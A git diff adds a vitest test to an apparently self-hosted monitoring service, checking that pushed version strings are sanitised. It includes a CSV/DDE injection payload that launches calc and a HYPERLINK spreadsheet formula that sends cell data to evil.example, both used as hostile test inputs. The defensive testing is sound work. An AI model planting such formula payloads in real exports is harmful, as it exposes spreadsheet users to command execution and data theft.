@@ -1,4 +1,4 @@
-import type { AdminMonitor, Incident, Overview } from '@heartline/shared';
+import type { AdminMonitor, Incident, Overview, SoftwareDetail } from '@heartline/shared';
 import { afterEach, describe, expect, it } from 'vitest';
 import { parsePush } from '../src/services/push.ts';
 import { ADMIN, type Harness, harness } from './helpers.ts';
@@ -208,5 +208,52 @@ describe('push monitors', () => {
     expect((await h.request(path)).status).toBe(200);
     expect((await h.request(path)).status).toBe(200);
     expect((await h.request(path)).status).toBe(429);
+  });
+
+  it('clean the versions they report and ignore ones that name no release', async () => {
+    h = await harness(yaml(), { env: { offline: true } });
+    const cookie = await h.login();
+    const created: AdminMonitor = await (
+      await h.request('/api/v1/admin/monitors', {
+        method: 'POST',
+        cookie,
+        json: {
+          group: 'Jobs',
+          spec: { id: 'deploy', name: 'Deploy', type: 'push', software: { product: 'my-app' } },
+        },
+      })
+    ).json();
+    const path = new URL(created.pushUrl as string).pathname;
+    const software = async (): Promise<SoftwareDetail> =>
+      (await h!.request('/api/v1/services/deploy/software', { cookie })).json();
+
+    await h.request(`${path}?version=v1.24.3`);
+    expect(await software()).toMatchObject({ version: '1.24.3', probeError: null });
+    await h.request(`${path}?version=latest`);
+    expect(await software()).toMatchObject({ version: '1.24.3', probeError: '"latest" is not a version' });
+    await h.request(path, { method: 'POST', json: { version: "-2+3+cmd|' /C calc'!A0" } });
+    expect(await software()).toMatchObject({ version: '1.24.3', probeError: '"-2" is not a version' });
+
+    // A tool's whole `--version` line.
+    await h.request(`${path}?version=${encodeURIComponent('my-app 1.24.3')}`);
+    expect(await software()).toMatchObject({ version: '1.24.3', previousVersion: null, probeError: null });
+    await h.request(path, { method: 'POST', json: { version: 'Docker version 27.0.3, build 7d4bcd8' } });
+    expect(await software()).toMatchObject({ version: '27.0.3', previousVersion: '1.24.3' });
+
+    // A build of your own may well be named by its commit.
+    await h.request(`${path}?version=a1b2c3d`);
+    expect(await software()).toMatchObject({
+      version: 'a1b2c3d',
+      previousVersion: '27.0.3',
+      probeError: null,
+    });
+
+    // Cleaning leaves nothing a spreadsheet or a chat message would act on.
+    const formula = '=HYPERLINK("http://evil.example/?x="&A1,"Update")';
+    expect((await h.request(path, { method: 'POST', json: { version: formula } })).status).toBe(200);
+    expect((await software()).version).toMatch(/^[0-9A-Za-z.-]+$/);
+    const csv = await (await h.request('/api/v1/software/report.csv', { cookie })).text();
+    expect(csv).toContain('deploy,my-app,');
+    expect(csv).not.toContain('HYPERLINK(');
   });
 });
